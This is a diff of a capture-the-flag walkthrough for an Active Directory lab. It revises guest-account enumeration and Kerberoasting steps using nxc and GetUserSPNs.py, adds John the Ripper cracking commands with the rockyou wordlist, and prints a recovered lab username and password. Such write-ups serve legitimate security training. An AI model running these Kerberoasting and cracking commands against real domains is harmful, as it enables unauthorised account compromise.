@@ -82,17 +82,26 @@ nxc smb ad.thm.local -u 'guest' -p '' --shares
 ```bash
 nxc ldap ad.thm.local -u 'guest' -p ''
 ```
-```bash
-nxc ldap ad.thm.local -u 'guest' -p '' --kerberoasting kerberoastables.txt
-```
+
 
 ---
 
 ### 2. Initial Access (Kerberoasting & Password Spraying)
 Perform **Kerberoasting** using the Guest account to request Service Principal Name (SPN) tickets and extract hashes.
+
 ```bash
-GetUserSPNs.py thm.local/guest -no-pass -dc-ip <TARGET_IP> -request -outputfile kerberoast.hashes
+nxc ldap ad.thm.local -u 'guest' -p '' --kerberoasting kerberoastables.txt
 ```
+or
+```bash
+GetUserSPNs.py thm.local/guest -no-pass -dc-ip ad.thm.local -request -outputfile kerberoast.hashes
+```
+```bash
+john kerberoastables.txt --wordlist=/usr/share/wordlists/rockyou.txt
+john --show kerberoastables.txt 
+```
+
+
 * Crack the retrieved hash using `John the Ripper` or `Hashcat` to recover the credentials for `CODY_ROY`:
   * **Username:** `CODY_ROY`
   * **Password:** `MKO)mko0`
